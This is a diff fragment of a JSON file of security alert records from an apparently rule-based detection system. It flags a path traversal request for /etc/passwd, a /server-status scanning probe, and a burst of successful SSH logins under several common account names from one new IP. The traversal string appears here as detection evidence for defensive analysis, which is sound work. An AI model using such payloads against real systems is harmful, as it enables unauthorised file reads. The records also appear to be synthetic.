+    "action": "export",
+    "object_type": "uri",
+    "object_id": "/download.php?file=../../etc/passwd",
+    "attack_type": "Path_Traversal",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "URI包含路径遍历特征"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "path_traversal"
+    ],
+    "evidence": {
+      "src_ip": "10.0.0.77",
+      "uri": "/download.php?file=../../etc/passwd /download.php?file=../../etc/passwd /download.php?file=../../etc/passwd /download.php?file=../../etc/passwd",
+      "matched": "../"
+    },
+    "related_event_ids": [
+      "LOG-20261129-2903"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-12-04T16:23:36.770516Z",
+    "related_logs_summary": "user=unknown src_ip=10.0.0.77 action=export result=fail resource=/download.php?file=../../etc/passwd"
+  },
+  {
+    "event_id": "b6aa1cd3-76fd-4a53-8138-a2d7020eb4e7",
+    "event_time": "2026-11-29T14:00:55Z",
+    "detect_time": "2026-12-04T16:23:36.770570Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "10.0.0.77",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "api_call",
+    "object_type": "uri",
+    "object_id": "/server-status",
+    "attack_type": "Scanning_Probe",
+    "risk_score": 20.0,
+    "risk_level": "low",
+    "risk_components": {
+      "rule_strength": 20,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 0,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "同源IP短时间大量敏感路径探测"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "scanning_probe"
+    ],
+    "evidence": {
+      "src_ip": "10.0.0.77",
+      "error_count_in_window": 5,
+      "window_minutes": 5,
+      "sample_uri": "/server-status /server-status /server-status /server-status"
+    },
+    "related_event_ids": [
+      "LOG-20261129-2906"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-12-04T16:23:36.770570Z",
+    "related_logs_summary": "user=unknown src_ip=10.0.0.77 action=api_call result=fail resource=/server-status"
+  },
+  {
+    "event_id": "anom-179f0b6547ccb11f3a1e90fdd527b9c5",
+    "event_time": "2026-12-01T20:00:05Z",
+    "detect_time": "2026-12-04T16:23:36.761358Z",
+    "tenant_id": "default",
+    "user_id": "root",
+    "src_ip": "198.51.100.230",
+    "host": "nas-host-01",
+    "source_type": "vpn",
+    "action": "login",
+    "object_type": "session",
+    "object_id": "sshd",
+    "attack_type": "account_takeover",
+    "risk_score": 27.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 20,
+      "baseline_deviation": 15,
+      "behavior_sensitivity": 0,
+      "event_correlation": 0,
+      "feedback_adjustment": -8
+    },
+    "rule_hits": [
+      "新IP登录"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "new_source_ip",
+      "maintenance_window"
+    ],
+    "evidence": {
+      "user_id": "root",
+      "new_ip": "198.51.100.230",
+      "risk_mitigations": [
+        "maintenance_window"
+      ]
+    },
+    "related_event_ids": [
+      "LOG-20261201-3001"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-12-04T16:23:36.761358Z",
+    "related_logs_summary": "user=root src_ip=198.51.100.230 action=login result=success resource=sshd"
+  },
+  {
+    "event_id": "anom-0da1bfc1d788c6869f09d9e47835c656",
+    "event_time": "2026-12-01T20:00:30Z",
+    "detect_time": "2026-12-04T16:23:36.761406Z",
+    "tenant_id": "default",
+    "user_id": "admin",
+    "src_ip": "198.51.100.230",
+    "host": "nas-host-01",
+    "source_type": "vpn",
+    "action": "login",
+    "object_type": "session",
+    "object_id": "sshd",
+    "attack_type": "account_takeover",
+    "risk_score": 27.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 20,
+      "baseline_deviation": 15,
+      "behavior_sensitivity": 0,
+      "event_correlation": 0,
+      "feedback_adjustment": -8
+    },
+    "rule_hits": [
+      "新IP登录"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "new_source_ip",
+      "maintenance_window"
+    ],
+    "evidence": {
+      "user_id": "admin",
+      "new_ip": "198.51.100.230",
+      "risk_mitigations": [
+        "maintenance_window"
+      ]
+    },
+    "related_event_ids": [
+      "LOG-20261201-3002"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-12-04T16:23:36.761406Z",
+    "related_logs_summary": "user=admin src_ip=198.51.100.230 action=login result=success resource=sshd"
+  },
+  {
+    "event_id": "anom-7957363f890c51ecc483c53e3931693e",
+    "event_time": "2026-12-01T20:01:05Z",
+    "detect_time": "2026-12-04T16:23:36.761452Z",
+    "tenant_id": "default",
+    "user_id": "oracle",
+    "src_ip": "198.51.100.230",
+    "host": "nas-host-01",
+    "source_type": "vpn",
+    "action": "login",
+    "object_type": "session",
+    "object_id": "sshd",
+    "attack_type": "account_takeover",
+    "risk_score": 27.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 20,
+      "baseline_deviation": 15,
+      "behavior_sensitivity": 0,
+      "event_correlation": 0,
+      "feedback_adjustment": -8
+    },
+    "rule_hits": [
+      "新IP登录"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "new_source_ip",
+      "maintenance_window"
+    ],
+    "evidence": {
+      "user_id": "oracle",
+      "new_ip": "198.51.100.230",
+      "risk_mitigations": [
+        "maintenance_window"
+      ]
+    },
+    "related_event_ids": [
+      "LOG-20261201-3003"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-12-04T16:23:36.761452Z",
+    "related_logs_summary": "user=oracle src_ip=198.51.100.230 action=login result=success resource=sshd"
+  },
+  {
+    "event_id": "anom-7a3f65e96230734996e7563019b0750c",
+    "event_time": "2026-12-01T20:01:40Z",
+    "detect_time": "2026-12-04T16:23:36.761495Z",
+    "tenant_id": "default",
+    "user_id": "test",
+    "src_ip": "198.51.100.230",
+    "host": "nas-host-01",
+    "source_type": "vpn",
+    "action": "login",
+    "object_type": "session",
+    "object_id": "sshd",
+    "attack_type": "account_takeover",
+    "risk_score": 27.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 20,
+      "baseline_deviation": 15,
+      "behavior_sensitivity": 0,
+      "event_correlation": 0,
+      "feedback_adjustment": -8
+    },
+    "rule_hits": [
+      "新IP登录"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "new_source_ip",
+      "maintenance_window"
+    ],
+    "evidence": {
+      "user_id": "test",
+      "new_ip": "198.51.100.230",
+      "risk_mitigations": [
+        "maintenance_window"
+      ]
+    },
+    "related_event_ids": [
+      "LOG-20261201-3004"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-12-04T16:23:36.761495Z",
+    "related_logs_summary": "user=test src_ip=198.51.100.230 action=login result=success resource=sshd"
+  },
+  {
+    "event_id": "anom-657c1ee657457d6eeda767608a7293d5",
+    "event_time": "2026-12-01T20:02:15Z",
+    "detect_time": "2026-12-04T16:23:36.761558Z",
+    "tenant_id": "default",
+    "user_id": "ops",
+    "src_ip": "198.51.100.230",
+    "host": "nas-host-01",
+    "source_type": "vpn",
+    "action": "login",
+    "object_type": "session",
+    "object_id": "sshd",
+    "attack_type": "account_takeover",
+    "risk_score": 27.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 20,
+      "baseline_deviation": 15,
+      "behavior_sensitivity": 0,
+      "event_correlation": 0,
+      "feedback_adjustment": -8
+    },
+    "rule_hits": [
+      "新IP登录"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "new_source_ip",
+      "maintenance_window"
+    ],
+    "evidence": {
+      "user_id": "ops",
+      "new_ip": "198.51.100.230",
+      "risk_mitigations": [
+        "maintenance_window"
+      ]
+    },
+    "related_event_ids": [
+      "LOG-20261201-3005"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-12-04T16:23:36.761558Z",
+    "related_logs_summary": "user=ops src_ip=198.51.100.230 action=login result=success resource=sshd"
   }
 ]
